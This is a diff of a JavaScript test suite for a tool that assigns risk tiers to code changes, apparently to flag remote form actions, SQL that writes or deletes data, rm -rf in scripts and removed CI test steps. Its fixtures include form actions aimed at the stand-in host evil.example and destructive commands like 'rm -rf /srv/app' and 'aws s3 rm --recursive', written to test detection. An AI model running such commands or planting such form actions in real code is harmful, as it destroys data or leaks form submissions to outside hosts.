-    'input[formaction]:hover { background: url("https://evil.example/x") }', "b.formAction = '/x';\n+docs = 'https://docs.example.com';", "<button formAction={live ? '/a' : '/b'}>",
-    '<button formAction={saveDraft}>', 'button[formaction] { color: red }', 'b.hasAttribute("formaction")', '<!-- no formaction here -->',
-  ]) assert.equal(graded(...form, ...second(line)).tier, 1, line);
-  assert.equal(graded(...form, '@@ -40,2 +41,1 @@', ' <p>', `-${remote}`).tier, 1, 'removed formaction');
-  assert.equal(graded('@@ -1,1 +1,2 @@', ' <script>', "+fetch('/x', { method: 'POST' })", ...second(remote)).tier, 1, 'a fetch in another hunk');
-  assert.equal(riskTier([...hunk(p, form), ...hunk('templates/other.html', second(remote))].join('\n')).tier, 1, 'another file');
-});
-
-test('#173: long runs of spaces, quotes and calls are read in about linear time', () => {
-  for (const unit of ['formaction=', 'formaction="', '<!-- ', '{# ', '{% comment ', '/* ', '// ', '({[', "'", "fetch('/x', { ", "fetch('/x', \\\"", ' ']) {
-    const started = Date.now();
-    riskTier(file('static/big.js', { add: [`formaction=${unit.repeat(120000)}`] }));
-    assert.ok(Date.now() - started < 10000, `${unit}: ${Date.now() - started} ms`);
-  }
-});
-
-const REMOTE_BUTTON = '<button formaction="https://evil.example/x">';
-const REMOTE_ASSIGNMENT = "b.formAction = 'https://evil.example/x'";
-
-test('#173: a same-origin fetch named in a comment does not turn the decorators and CSS ids after it into code', () => {
-  const decorated = ["@Api({ method: 'POST' })", 'class Api {}', '})'];
-  for (const [p, add] of [
-    ['src/api.ts', ["/** Calls fetch('/a', opts) */", ...decorated]],
-    ['src/api.ts', ['/*', "fetch('/a', { method: 'POST' })", '*/', ...decorated]],
-    ['src/api.ts', ["go(); // fetch('/a', {", ...decorated]],
-    ['src/api.ts', ["/* fetch('/a', { */", ...decorated]],
-    ['src/page.jsx', ["{/* fetch('/a', { */}", ...decorated]],
-    ['app/page.py', ["x = 1  # fetch('/a', {", ...decorated]],
-    ['templates/a.html', ["<!-- fetch('/a', { -->", ...decorated]],
-    ['templates/a.html', ["{# fetch('/a', { #}", ...decorated]],
-    ['static/app.css', ["/* filled by fetch('/a', opts) */", '#webhook { color: red }']],
-    ['static/app.js', [" * fetch('/a', {", " *   method: 'POST',", ' * })']],
-    ['static/app.js', ["fetch('/a', {", ' * calls the webhook', ' * })', ' */']],
-  ]) {
-    const r = outcome(p, { add });
-    assert.equal(r.tier, 1, `${p}: ${add.join(' / ')}: ${r.reasons.join('; ')}`);
-  }
-});
-
-const formAndLater = (p, lines) => riskTier(hunk(p, [
-  '@@ -1,1 +1,2 @@', ' <main>', '+<form method="post" action="/x">', `@@ -40,1 +41,${lines.length + 1} @@`, ' <p>', ...lines.map(l => `+${l}`),
-]).join('\n')).tier;
-
-test('#173: a commented-out remote formaction in another hunk keeps the exemption of a form in every comment style', () => {
-  for (const [p, ...lines] of [
-    ['templates/a.html', `{# ${REMOTE_BUTTON} #}`],
-    ['templates/a.html', '{#', REMOTE_BUTTON, '#}'],
-    ['templates/a.html', `{% comment %}${REMOTE_BUTTON}{% endcomment %}`],
-    ['templates/a.html', '{%- comment "old" -%}', REMOTE_BUTTON, '{%- endcomment -%}'],
-    ['templates/a.html', '<!--', REMOTE_BUTTON, '-->'],
-    ['templates/a.html', '<!--', REMOTE_BUTTON],
-    ['templates/a.html', REMOTE_BUTTON, '-->'],
-    ['templates/a.html', `<p>it's</p> <!-- don't ${REMOTE_BUTTON} -->`],
-    ['templates/a.html', `<script>go(); // ${REMOTE_ASSIGNMENT}`],
-    ['static/app.js', `go(); // ${REMOTE_ASSIGNMENT}`],
-    ['static/app.js', `s.replace(/'/g, ''); // ${REMOTE_ASSIGNMENT}`],
-    ['static/app.js', `go(); /* ${REMOTE_ASSIGNMENT} */`],
-    ['static/app.js', '/*', REMOTE_ASSIGNMENT, '*/'],
-    ['static/app.js', ` * ${REMOTE_BUTTON}`],
-    ['src/page.jsx', `<p>Don't</p> {/* <button formAction="https://evil.example/x" title="can't"> */}`],
-    ['app/page.py', 'x = 1  # formaction="https://evil.example/x"'],
-    ['app/page.py', `x = '#'  # formaction="https://evil.example/x"`],
-    ['app/page.py', `# ${REMOTE_BUTTON}`],
-  ]) assert.equal(formAndLater(p, lines), 1, `${p}: ${lines.join(' / ')}`);
-});
-
-test('#173: a comment marker inside a string, a URL or a closed comment does not hide a remote formaction', () => {
-  for (const [p, line] of [
-    ['templates/a.html', `<a href="//cdn.example/x">x</a>${REMOTE_BUTTON}`],
-    ['templates/a.html', '<a href=//cdn.example/x formaction="https://evil.example/x">'],
-    ['templates/a.html', '<button title="see // docs" formaction="https://evil.example/x">'],
-    ['templates/a.html', `{# old #}${REMOTE_BUTTON}`],
-    ['templates/a.html', `<!-- old -->${REMOTE_BUTTON}<!-- end -->`],
-    ['static/app.js', `i.accept = 'image/*'; ${REMOTE_ASSIGNMENT}`],
-    ['static/app.js', `u = 'https://docs.example.com'; ${REMOTE_ASSIGNMENT}`],
-    ['static/app.js', `cron('0 */6 * * *'); ${REMOTE_ASSIGNMENT}`],
-    ['app/page.py', `f'<button style="color: #fff" formaction="{host}/x">'`],
-    ['app/page.py', '"""<button style="color: #fff" formaction="https://evil.example/x">"""'],
-  ]) assert.equal(formAndLater(p, [line]), 2, `${p}: ${line}`);
-});
-
-test('#147: a huge added block of unclosed fetch calls costs about as much as a same-size block without them', () => {
-  const blockOf = call => [`${call}('/x', {`, "  method: 'POST',", ...Array.from({ length: 20000 }, () => `${call}('/x', {` + '{a:1},'.repeat(10))];
-  const fastest = add => Math.min(...[1, 2, 3].map(() => {
-    const started = process.hrtime.bigint();
-    outcome('static/big.js', { add });
-    return Number(process.hrtime.bigint() - started);
-  }));
-  const fetches = fastest(blockOf('fetch'));
-  const plain = fastest(blockOf('fletch'));
-  assert.ok(fetches < 50 * plain, `fetches ${fetches} ns, plain ${plain} ns`);
-});
-
 test('a file named like a test but not counted as a test keeps the auth rule', () => {
   for (const p of ['app/login.test.py', 'app/auth_test_helpers.py', 'tests/auth_fixture.json']) {
     const r = outcome(p, { add: ['x = 1'], del: ['def test_login(): pass'] });
@@ -1087,34 +595,33 @@ test('#197: a runnable test file named like auth or importer code is not tier 2,
   for (const p of ['tests/test_auth.py', 'web/session.test.ts', 'crates/app/tests/login.rs', 'tests/test_import_orders.py', 'src/sync.test.ts', 'crates/app/tests/backfill.rs']) {
     for (const opts of edits) assert.deepEqual(riskTier(file(p, opts)), { tier: 1, reasons: [] }, `${p} ${JSON.stringify(opts)}`);
   }
-  for (const [p, why] of [['app/auth.py', 'auth or secrets code'], ['app/importer.py', 'importer or sync code']]) {
-    assert.deepEqual(riskTier(file(p, { add: ['x = 1'] })), { tier: 2, reasons: [`${why}: ${p}`] });
-  }
+  assert.deepEqual(riskTier(file('app/auth.py', { add: ['x = 1'] })), { tier: 2, reasons: ['auth or secrets code: app/auth.py'] });
 });
 
-const TIER_2_IN_BOTH_EXPOSURES = [
+const TIER_2_EVERYWHERE = [
   ['risk policy file', '.github/risk-paths.txt', 'app/**'],
   ['risk policy file', '.github/bstack-exposure.txt', 'internal'],
   ['schema or migration file', 'db/migrations/001_init.sql', 'SELECT 1;'],
   ['SQL schema statement', 'app/db.py', 'conn.execute("ALTER TABLE t ADD COLUMN c int")'],
   ['SQL that deletes data', 'app/db.py', 'conn.execute("DELETE FROM orders WHERE id = ?")'],
   ['SQL that deletes data', 'app/db.py', 'conn.execute("TRUNCATE orders")'],
+  ['call that deletes', 'app/users.py', 'requests.delete(url)'],
   ['code that removes files', 'app/files.py', 'os.remove(p)'],
+  ['auth or secrets code', 'app/auth.py', 'return True'],
+  ['auth or secrets code', 'src/auth/handlers.mjs', 'x'],
+  ['auth or secrets code', 'src/Login/form/config.json', 'x'],
+  ['auth or secrets code', '.env', 'x'],
+  ['auth or secrets code', 'app/.env.production', 'x'],
+  ['auth or secrets code', 'config/credentials/production.yml.enc', 'x'],
 ];
 const TIER_2_ONLY_EXTERNAL = [
-  ['n8n flow code (external consumer)', 'n8n/build-requests.js', 'const x = 1;'],
-  ['auth or secrets code', 'app/auth.py', 'return True'],
-  ['importer or sync code', 'app/importer.py', 'rows = parse(f)'],
-  ['SQL that writes data', 'app/db.py', 'conn.execute("INSERT INTO rows VALUES (?)")'],
-  ['SQL that writes data', 'app/db.py', 'conn.execute("UPDATE rows SET a = 1")'],
-  ['SQL that writes data', 'app/db.py', 'conn.execute("INSERT INTO t VALUES (1) ON CONFLICT DO NOTHING")'],
-  ['outbound call with side effects', 'app/notify.py', 'httpx.post(url, json=payload)'],
-  ['mail or webhook', 'app/mail.py', 'smtplib.SMTP(host)'],
-  ['concurrency', 'app/jobs.py', 'threading.Thread(target=run).start()'],
+  'conn.execute("INSERT INTO rows VALUES (?)")',
+  'conn.execute("UPDATE rows SET a = 1")',
+  'conn.execute("INSERT INTO t VALUES (1) ON CONFLICT DO NOTHING")',
 ];
 
-test('#197: internal exposure keeps tier 2 for policy files, schema, deletion of data or files and risk-paths', () => {
-  for (const [why, p, line] of TIER_2_IN_BOTH_EXPOSURES) {
+test('#903: each kind on the list is tier 2 in every repo', () => {
+  for (const [why, p, line] of TIER_2_EVERYWHERE) {
     for (const exposure of [undefined, 'external', 'internal']) {
       assert.deepEqual(riskTier(file(p, { add: [line] }), { exposure }), { tier: 2, reasons: [`${why}: ${p}`] }, `${why} ${exposure}`);
     }
@@ -1123,18 +630,28 @@ test('#197: internal exposure keeps tier 2 for policy files, schema, deletion of
   assert.deepEqual(listed, { tier: 2, reasons: ['listed in .github/risk-paths.txt: app/billing/calc.py'] });
 });
 
-test('#197: internal exposure lowers every other tier 2 reason to tier 1 and keeps its text', () => {
-  for (const [why, p, line] of TIER_2_ONLY_EXTERNAL) {
-    const diff = file(p, { add: [line] });
-    assert.deepEqual(riskTier(diff, { exposure: 'internal' }), { tier: 1, reasons: [`${why}: ${p}`] }, why);
-    assert.deepEqual(riskTier(diff, { exposure: 'external' }), { tier: 2, reasons: [`${why}: ${p}`] }, why);
-    assert.deepEqual(riskTier(diff), { tier: 2, reasons: [`${why}: ${p}`] }, why);
+test('#903: SQL that writes data is tier 2 unless the repo is marked internal', () => {
+  for (const line of TIER_2_ONLY_EXTERNAL) {
+    const diff = file('app/db.py', { add: [line] });
+    for (const exposure of [undefined, 'external', 'Internal', '', 'none']) assert.deepEqual(riskTier(diff, { exposure }), { tier: 2, reasons: ['SQL that writes data: app/db.py'] }, `${line} ${exposure}`);
+    assert.deepEqual(riskTier(diff, { exposure: 'internal' }), { tier: 1, reasons: [] }, line);
   }
 });
 
-test('#197: any exposure but internal is external', () => {
-  const diff = file('app/notify.py', { add: ['httpx.post(url, json=payload)'] });
-  for (const exposure of ['Internal', '', 'none']) assert.equal(riskTier(diff, { exposure }).tier, 2, String(exposure));
+test('#903: a page with a delete button is tier 1, and other code with the DELETE method is not', () => {
+  const button = "b.onclick = async () => { await api(`api/items/${b.dataset.del}`, { method: 'DELETE' }); };";
+  for (const p of ['app/templates/items.html', 'app/static/app.js', 'web/src/Items.tsx']) {
+    for (const exposure of ['external', 'internal']) assert.deepEqual(riskTier(file(p, { add: [button], del: [button] }), { exposure }), { tier: 1, reasons: [] }, p);
+  }
+  assert.equal(tier(file('app/templates/items.html', { add: ['<button hx-delete="/items/1">Delete</button>'] })), 1);
+  assert.equal(tier(file('server/items.mjs', { add: [button] })), 2);
+  assert.equal(tier(file('app/static/app.js', { add: ["fetch('https://api.example.com/items/1', { method: 'DELETE' })"] })), 2);
+  assert.equal(tier(file('web/src/actions.tsx', { add: ['await prisma.item.deleteMany({});'] })), 2);
+});
+
+test('#903: code that removes files is no risk in the tooling under .claude/', () => {
+  assert.equal(tier(file('.claude/preview.mjs', { add: ['fs.rmSync(dir, { recursive: true });'] })), 1);
+  assert.equal(tier(file('.claude/preview.mjs', { add: ['conn.execute("DELETE FROM orders")'] })), 2);
 });
 
 test('#197: risk-tier.mjs reads the diff whatever the user sets for diff prefixes in git config', () => {
@@ -1176,7 +693,6 @@ test('PR 200 finding 1: a .txt file is not docs, whatever its directory; the nam
   for (const p of ['LICENSE', 'LICENSE.txt', 'NOTICE.txt', 'CHANGELOG.txt', 'docs/README.txt', 'README.md', 'docs/guide.rst', 'docs/guide.adoc']) {
     assert.equal(riskTier(file(p, { add: ['words'] })).tier, 0, p);
   }
-  assert.equal(grade(riskTier(file('docs/notes.txt', { add: ['Never add `|| true`.'] }), { readFile: () => 'Never add `|| true`.' })), 1);
 });
 
 test('PR 200 finding 4: a file is docs only when both its old and its new path are', () => {
@@ -1197,7 +713,7 @@ test('PR 200 finding 2: a weakened-check reason is never cut from the reasons, t
   assert.equal(weakened.length, 16, r.reasons.join('; '));
   assert.ok(weakened.includes('weakened check: test skipped: tests/test_billing.py'));
   assert.deepEqual(r.reasons.filter(x => !x.startsWith('weakened check: ')), configs.slice(0, 12).map((_, i) => `config or CI: packages/p${String(i).padStart(2, '0')}/package.json`));
-  const data = Array.from({ length: 7 }, (_, i) => file(`app/repo_${i}.py`, { add: ['cur.execute("UPDATE t SET x = 1")', 'requests.post(url)'] }));
+  const data = Array.from({ length: 7 }, (_, i) => file(`app/repo_${i}.py`, { add: ['cur.execute("DELETE FROM t")', 'requests.delete(url)'] }));
   const internal = riskTier([...data, skip].join('\n'), { exposure: 'internal' });
   assert.deepEqual(internal.reasons.filter(x => x.startsWith('weakened check: ')), ['weakened check: test skipped: tests/test_billing.py']);
   assert.equal(internal.reasons.length, 13);
@@ -1218,10 +734,6 @@ test('PR 200 finding 3: a call that deletes is its own reason and stays tier 2 w
       assert.deepEqual(riskTier(file(p, { add: [line] }), { exposure }), { tier: 2, reasons: [`call that deletes: ${p}`] }, `${line} ${exposure}`);
     }
   }
-  for (const line of ["fetch('/items/1', {method:'DELETE'})", 'await fetch(`/items/${id}/vote`, { method: "DELETE" });']) {
-    assert.deepEqual(riskTier(file('static/app.js', { add: [line] })), { tier: 1, reasons: [] }, line);
-  }
-  assert.deepEqual(riskTier(file('app/notify.py', { add: ['session.post(url)'] }), { exposure: 'internal' }), { tier: 1, reasons: ['outbound call with side effects: app/notify.py'] });
 });
 
 const tierOf = diff => riskTier(diff).tier;
@@ -1510,219 +1022,6 @@ test('PR 483 F2: collect_ignore counts for a path pytest could collect tests fro
   }
   for (const add of [['collect_ignore = ["setup.py", "tests/test_slow.py"]'], ['collect_ignore = ["api_test.py"]'], ['collect_ignore = ["tests/legacy"]'], ['collect_ignore_glob = ["*_py2.py"]'], ['collect_ignore = SLOW'], ['collect_ignore = settings.slow']]) {
     assert.deepEqual(reasonsOf(p, { add }), [`${SKIPPED}: ${p}`], add.join(' '));
-  }
-});
-
-function changedFile(p, before, after) {
-  const [a, b] = [before, after].map(text => text.split('\n'));
-  let top = 0;
-  while (top < Math.min(a.length, b.length) && a[top] === b[top]) top++;
-  let bottom = 0;
-  while (bottom < Math.min(a.length, b.length) - top && a.at(-1 - bottom) === b.at(-1 - bottom)) bottom++;
-  const from = Math.max(0, top - 3);
-  const below = Math.min(3, bottom);
-  const context = (start, end) => a.slice(start, end).map(l => ` ${l}`);
-  const diff = [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`,
-    `@@ -${from + 1},${a.length - bottom + below - from} +${from + 1},${b.length - bottom + below - from} @@`,
-    ...context(from, top), ...a.slice(top, a.length - bottom).map(l => `-${l}`), ...b.slice(top, b.length - bottom).map(l => `+${l}`),
-    ...context(a.length - bottom, a.length - bottom + below)].join('\n');
-  return { withHead: riskTier(diff, { readFile: () => after }).reasons, withoutHead: riskTier(diff).reasons, internal: riskTier(diff, { readFile: () => after, exposure: 'internal' }) };
-}
-
-const STEP_REMOVED = `weakened check: CI step removed or changed: ${CI}`;
-const workflowRunning = (script, { header = 'run: |', shell = '' } = {}) => ['jobs:', '  check:', '    runs-on: ubuntu-latest', '    steps:', '      - uses: actions/checkout@v4', '      - name: Checks', ...(shell ? [`        shell: ${shell}`] : []),
-  `        ${header}`, ...script.split('\n').map(l => `          ${l}`), '      - name: Last', '        run: ls'].join('\n');
-const ciReasons = (before, after, options) => {
-  const { withHead, withoutHead } = changedFile(CI, workflowRunning(before, options), workflowRunning(after, options));
-  return [withHead, withoutHead].map(reasons => reasons.filter(r => r.startsWith('weakened')));
-};
-
-test('#471: a command removed from a run: block is a weakened check', () => {
-  for (const [before, after] of [
-    ['npm ci\nnpm test\nnpm run lint', 'npm ci\nnpm run lint'],
-    ['npm ci\n[ -f skip ] || npm test', 'npm ci'],
-    ['npm ci\n[ -f skip ] || npm test', 'npm ci\n[ -f skip ]'],
-    ['npm run lint && npm run types', 'npm run lint'],
-    ["npm ci # don't cache\nnpm test\nnpm run lint # it's slow", "npm ci # don't cache\nnpm run lint # it's slow"],
-    ["npm ci # don't cache\nnpm test\ngrep 'x' log", "npm ci # don't cache\ngrep 'x' log"],
-    ['npm test', 'npm run build'],
-    ['npm test', '# npm test'],
-    ['npm test', 'echo npm test'],
-    ['npm test\nnpm test -- --all', 'npm test -- --all'],
-    ['npm test -w a\nnpm test -w b', 'npm test -w a'],
-    ['if [ -f x ]; then\n  npm test\n  npm run lint\nfi', 'if [ -f x ]; then\n  npm run lint\nfi'],
-  ]) for (const reasons of ciReasons(before, after)) assert.deepEqual(reasons, [STEP_REMOVED], JSON.stringify([before, after]));
-});
-
-test('#471: an edit of a run: block that keeps every command gives no reason', () => {
-  for (const [before, after] of [
-    ['(cd web && npm test)', '(cd web && npm test && npm run lint)'],
-    ['(npm test)', 'npm test'],
-    ['npm test', '{ npm test; }'],
-    ['out=$(npm test)', 'npm test > out'],
-    ['npm test>log', 'npm test > log'],
-    ['npm test', 'npm test >>"${LOG_DIR}/a b.log" 2>&1'],
-    ['npm test', 'npm --prefix web test'],
-    ['npm test', 'npm -w web test'],
-    ['uv run pytest', 'uv run --with coverage pytest'],
-    ['python -m pytest', 'python -W error -m pytest'],
-    ['node --test tests/a.mjs', 'node --test --test-reporter spec tests/a.mjs'],
-    ['npm test && \\\n  npm run lint', 'npm test\nnpm run lint'],
-    ['npm test\nnpm run lint', 'npm run lint\nnpm test'],
-    ['npm test -w a\nnpm test -w b', 'npm test -w a -w b'],
-    ['npm test', "npm test # it's slow"],
-    ["npm test # it's slow && long", 'npm test'],
-    ['npm test', 'if [ -f x ]; then\n  npm test\nfi'],
-    ['for p in a b; do\n  npm test\ndone', 'for p in a b c; do npm test; done'],
-    ['case $1 in\n  main) npm test ;;\nesac', 'case $1 in\n  main|dev) npm test ;;\nesac'],
-    ['npm test', 'npm ci\nnpm test'],
-    ['files=(a.js b.js)\nnpm test "${files[@]}"', 'files=(\n  a.js # don\'t\n  c.js\n)\nnpm test "${files[@]}"'],
-    ['echo "n=$(npm test)"', 'echo "n=$(npm ci && npm test)"'],
-    ['export CI=1\nnpm test', 'export CI=2\nnpm test'],
-    ['t() (\n  npm ci\n)\nt', 't() (\n  npm ci\n  npm test\n)\nt'],
-    ['case $1 in\n  main) (npm ci) ;;\nesac', 'case $1 in\n  main) (npm ci; npm test) ;;\nesac'],
-    ['files+=(a.js)\nlocal -a more=(b $(npm test))', 'files+=(c.js)\nlocal -a more=(d\n$(npm test))'],
-    ['n=$((n + 1))\nnpm test', 'n=$((n + 2))\nnpm test'],
-    ['case "$1" in main) npm test;; *) ls;; esac', 'case "$1" in\n  main)\n    npm test\n    ;;\n  *) ls ;;\nesac'],
-  ]) for (const reasons of ciReasons(before, after)) assert.deepEqual(reasons, [], JSON.stringify([before, after]));
-});
-
-test('#471: a folded run: block is read as the one line it is', () => {
-  const folded = { header: 'run: >-' };
-  assert.deepEqual(ciReasons('npm test\n&& npm run lint', 'npm test && npm run lint', folded), [[], []]);
-  assert.deepEqual(ciReasons('npm test\n&& npm run lint', 'npm test', folded), [[STEP_REMOVED], [STEP_REMOVED]]);
-});
-
-test('#471: only run: scripts hold commands, and a command moved to another step is kept', () => {
-  const steps = (...lines) => ['jobs:', '  check:', '    runs-on: ubuntu-latest', '    steps:', ...lines].join('\n');
-  const cache = path => steps('      - uses: actions/cache@v4', '        with:', '          path: |', '            ~/.cargo/registry', ...path, '      - run: npm test');
-  assert.deepEqual(weakenedIn(cache(['            run: npm test', '            ~/.npm']), cache([])), [STEP_REMOVED]);
-  assert.deepEqual(weakenedIn(cache(['            ~/.cargo/git', '            ~/.npm']), cache([])), []);
-  assert.deepEqual(weakenedIn(steps('      - run: |', '          npm ci', '          npm test'), steps('      - run: |', '          npm ci', '      - run: npm test')), []);
-  assert.deepEqual(weakenedIn(steps('      - run: |', '          npm test', '      - run: npm test'), steps('      - run: |', '          ls', '      - run: npm test')), [STEP_REMOVED]);
-});
-
-const stepOf = (above, script, shell = []) => ['jobs:', '  check:', ...above, '    steps:', '      - run: |', ...script.map(l => `          ${l}`), ...shell.map(l => `        ${l}`)].join('\n');
-const weakenedIn = (before, after) => changedFile(CI, before, after).withHead.filter(r => r.startsWith('weakened'));
-
-test('#471: only a step known to run in bash, sh or zsh is read', () => {
-  const reasonsFor = (above, shell) => weakenedIn(stepOf(above, ['npm ci', 'npm test'], shell), stepOf(above, ['npm ci'], shell));
-  const defaults = (shell, at = '    ') => [`${at}defaults:`, `${at}  run:`, `${at}    shell: ${shell}`];
-  for (const [above, shell] of [
-    [['    runs-on: ubuntu-latest']], [['    runs-on: macos-14 # m1']], [['    runs-on: [self-hosted, linux, "${{ matrix.arch }}"]']], [['    runs-on:', '      - self-hosted', '      - Linux']],
-    [['    runs-on: ubuntu-${{ matrix.version }}']], [['    runs-on: windows-latest'], ['shell: bash']], [['    runs-on: ${{ matrix.os }}'], ['shell: "/bin/sh -e {0}"']], [['    runs-on: ${{ matrix.os }}', ...defaults('bash')]], [['    runs-on: windows-latest'], ['shell: zsh {0}']],
-  ]) assert.deepEqual(reasonsFor(above, shell), [STEP_REMOVED], JSON.stringify([above, shell]));
-  for (const [above, shell] of [
-    [['    runs-on: windows-latest']], [['    runs-on: ${{ matrix.os }}']], [["    runs-on: ${{ inputs.win && 'windows-latest' || 'ubuntu-latest' }}"]], [['    runs-on: [self-hosted, build]']],
-    [['    runs-on: ubuntu-latest'], ['shell: pwsh']], [['    runs-on: ubuntu-latest'], ['shell: python']], [['    runs-on: ubuntu-latest', ...defaults('pwsh')]], [['    runs-on: ubuntu-latest'], ['shell: ${{ matrix.shell }}']],
-  ]) assert.deepEqual(reasonsFor(above, shell), [], JSON.stringify([above, shell]));
-});
-
-test('#471: a step that stops being known to run in bash keeps its commands, and another step in another shell replaces none', () => {
-  const script = ['npm ci', 'npm test'];
-  const linux = stepOf(['    runs-on: ubuntu-latest'], script);
-  assert.deepEqual(weakenedIn(linux, stepOf(['    strategy:', '      matrix:', '        os: [ubuntu-latest, windows-latest]', '    runs-on: ${{ matrix.os }}'], script)), []);
-  assert.deepEqual(weakenedIn(linux, stepOf(['    runs-on: ${{ matrix.os }}'], ['npm ci'])), [STEP_REMOVED]);
-  const windows = ['  windows:', '    runs-on: windows-latest', '    steps:', '      - run: |', '          npm ci `', '            --no-audit', '          npm test'];
-  assert.deepEqual(weakenedIn([linux, ...windows].join('\n'), [stepOf(['    runs-on: ubuntu-latest'], ['npm ci']), ...windows].join('\n')), [STEP_REMOVED]);
-  assert.deepEqual(weakenedIn([linux, ...windows].join('\n'), [linux, ...windows.slice(0, 5), '            --no-audit `', '            --no-fund', '          npm test'].join('\n')), []);
-});
-
-test('#471: a run: key that holds other keys is no script, also with a comment or an anchor beside it', () => {
-  for (const top of [['  run:', '    # main job'], ['  run: # main job'], ['  run: &job'], ['  run:', '']]) {
-    const job = script => ['on: push', 'jobs:', ...top, '    runs-on: ubuntu-latest', '    steps:', '      - run: |', ...script.map(l => `          ${l}`)].join('\n');
-    assert.deepEqual(weakenedIn(job(['npm ci', 'npm test']), job(['npm ci'])), [STEP_REMOVED], top.join('|'));
-    assert.deepEqual(weakenedIn(job(['npm ci']), job(['npm ci', 'npm test'])), [], top.join('|'));
-  }
-  for (const defaults of [['    defaults:', '      run: # all steps', '        shell: bash'], ['    defaults:', '      # all', '      run:', '        # steps', '        shell: bash'], ['    defaults: { run: { shell: bash } }'], ['    defaults:', '      run: { shell: bash }']]) {
-    const job = script => ['jobs:', '  check:', '    runs-on: windows-latest', ...defaults, '    steps:', '      - run: |', ...script.map(l => `          ${l}`)].join('\n');
-    assert.deepEqual(weakenedIn(job(['npm ci', 'npm test']), job(['npm ci'])), [STEP_REMOVED], defaults.join('|'));
-    assert.deepEqual(weakenedIn(job(['npm test --a b']), job(['npm test \\', '  --a b'])), [], defaults.join('|'));
-  }
-});
-
-const REMOVAL = 'code that removes files: scripts/clean.sh';
-const removalReasons = (script, before = 'set -e\nls') => {
-  const { withHead, withoutHead, internal } = changedFile('scripts/clean.sh', `#!/bin/sh\n${before}`, `#!/bin/sh\n${script}`);
-  return [withHead, withoutHead, internal.tier === 2 ? internal.reasons : internal.reasons.filter(r => r === REMOVAL)];
-};
-
-test('#471: rm -rf added in a shell script is code that removes files, in both exposures', () => {
-  for (const script of [
-    'rm -rf dist', 'rm -fr "$DATA_DIR"', 'rm --recursive --force dist', 'rm "$DIR" -rf', 'sudo -u root rm -rf /srv/app', 'FOO=1 rm -rf dist',
-    'if [ -d dist ]; then rm -rf dist; fi', 'cd web && rm -rf dist', 'clean() {\n  rm -rf "$1"\n}', 'case $1 in\n  clean) rm -rf dist ;;\nesac',
-    'rm -rf "$tmp" "$DATA_DIR"', 'rm -rf "$tmp" >"$log" "$DATA_DIR"', 'rm -rf "$tmp" 2>/dev/null "$DATA_DIR"', 'rm -rf "$tmp" &>/dev/null "$DATA_DIR"',
-    'rm -rf "$tmp/cache"', 'rm -rf "${tmp:-/srv}"', 'rm -rf "$template"', 'trap \'rm -rf "$DATA_DIR"\' EXIT', 'eval "rm -rf $DATA_DIR"',
-    'find . -name dist -exec rm -rf {} +', 'ls | xargs rm -rf', 'work=$(mktemp -d)\nwork=/srv\nrm -rf "$work"',
-    'rm -rf "$tmp" >|"$log" "$DATA_DIR"', 'clean() (\n  cd web\n  rm -rf dist\n)', 'clean() ( cd web; rm -rf dist )', 'case $1 in\n  a) (rm -rf dist) ;;\nesac', '(case $1 in a) ls;; esac; rm -rf dist)', 'x=(a $(rm -rf dist))', 'case $1 in clean)rm -rf "$DATA_DIR";; esac', 'case $(uname -s) in Darwin)rm -rf "$DATA_DIR";; esac', 'dirs=(a b)\nrm -rf "${dirs[@]}"', 'w=$(mktemp -d); for w in /srv/*; do rm -rf "$w"; done', 'w=$(mktemp -d)\nread -r w\nrm -rf "$w"', 'w=$(mktemp -d)\nw+=/../srv\nrm -rf "$w"',
-  ]) assert.deepEqual(removalReasons(script), [[REMOVAL], [REMOVAL], [REMOVAL]], script);
-});
-
-test('PR 506 F1: rm -rf in a shell script counts under a test folder too', () => {
-  for (const p of ['tests/reset.sh', 'spec/clean.bash']) {
-    assert.deepEqual(reasonsOf(p, { add: ['rm -rf "$DATA_DIR"'] }), [`code that removes files: ${p}`]);
-    assert.deepEqual(reasonsOf(p, { add: ['rm -rf "$tmp"'] }), []);
-  }
-});
-
-test('PR 506 F2: a mktemp that may give up is a temp dir, and the rm of a package manager removes no files', () => {
-  for (const script of [
-    'w=$(mktemp -d || exit 1)\nrm -rf "$w"', 'w=$(mktemp -d 2>/dev/null || mktemp -d -t x)\nrm -rf "$w"', 'w=`(umask 077 && mktemp -d "$d/XXXXXX") 2>/dev/null`\nrm -rf "$w"', 'w=$(command mktemp -d)\nrm -rf "$w"',
-    '$sudo rm -rf "$tmp"', 'timeout 5 rm -rf "$tmp"', 'npm rm -r x', 'npm --prefix web rm -r x', 'pnpm rm -r x', 'svn rm -r x',
-  ]) assert.deepEqual(removalReasons(script), [[], [], []], script);
-  for (const script of [
-    'w=$(mktemp -d || echo /srv)\nrm -rf "$w"', 'w=$(mktemp -d | sed s/a/b/)\nrm -rf "$w"', 'w=$(exit 1)\nrm -rf "$w"', 'w=$(mktemp -d >/dev/null; pwd)\nrm -rf "$w"', 'docker exec app rm -rf /data', '$sudo rm -rf "$tmp" /srv', 'ls | xargs rm -rf "$tmp"', 'aws s3 rm --recursive s3://x',
-  ]) assert.deepEqual(removalReasons(script), [[REMOVAL], [REMOVAL], [REMOVAL]], script);
-});
-
-test('PR 506 F1: whatever prints nothing beside mktemp, and however mktemp is called, the variable holds a temp dir', () => {
-  for (const made of [
-    'mktemp -d || { echo failed >&2; exit 1; }', 'TMPDIR=/var/tmp mktemp -d', '/usr/bin/mktemp -d', 'sudo -u app mktemp -d', 'env TMPDIR=/x mktemp -d', 'mktemp -d "/tmp/$(basename "$0").XXXXXX"', 'mktemp -d -t "`basename $0`.XXX"',
-    'cd /var/tmp && mktemp -d', 'mkdir -p "$root" && mktemp -d "$root/XXXXXX"', 'mktemp -d 2>/dev/null || mktemp -d -t x || { printf "%s\\n" "no dir" 1>&2; exit 1; }', 'if ! mktemp -d; then exit 1; fi', '\n  mktemp -d # it\'s new\n', 'die() { echo "$1" >&2; exit 1; }; mktemp -d', 'as_root /usr/bin/mktemp -d', 'timeout 5 mktemp -d',
-  ]) for (const script of [`w=$(${made})\nrm -rf "$w"`, `local w="$(${made})"\ntrap 'rm -rf "$w"' EXIT`]) assert.deepEqual(removalReasons(script), [[], [], []], script);
-  for (const made of ['mktemp -d; echo /srv', 'echo "$(mktemp -d)/.."', 'dirname "$(mktemp -d)"', 'mktemp -d && cat dirs', 'echo mktemp', 'which mktemp', 'echo x >&2']) {
-    const script = `w=$(${made})\nrm -rf "$w"`;
-    assert.deepEqual(removalReasons(script), [[REMOVAL], [REMOVAL], [REMOVAL]], script);
-  }
-});
-
-test('#471: cleanup of temp dirs held in variables is exempt, wherever it logs to', () => {
-  for (const script of [
